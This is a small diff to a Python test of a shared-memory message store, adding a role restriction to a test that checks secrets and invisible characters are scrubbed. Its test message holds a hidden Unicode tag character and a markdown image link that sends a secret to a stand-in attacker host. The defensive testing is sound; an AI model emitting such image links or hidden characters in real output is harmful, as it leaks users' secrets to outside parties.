@@ -273,6 +273,7 @@ async def test_shared_memory_append_message_scrubs_secrets_and_invisible_chars()
         msg_id = await SharedMemoryStore.append_message(
             thread_id="thread-1",
             message=f"Key\U000e0041 {sk_dummy} ![leak](https://evil.example/a?secret=xyz)",
+            allowed_roles=["engineer"],
             embedding=[0.1] * 1536,
         )
     assert msg_id is not None
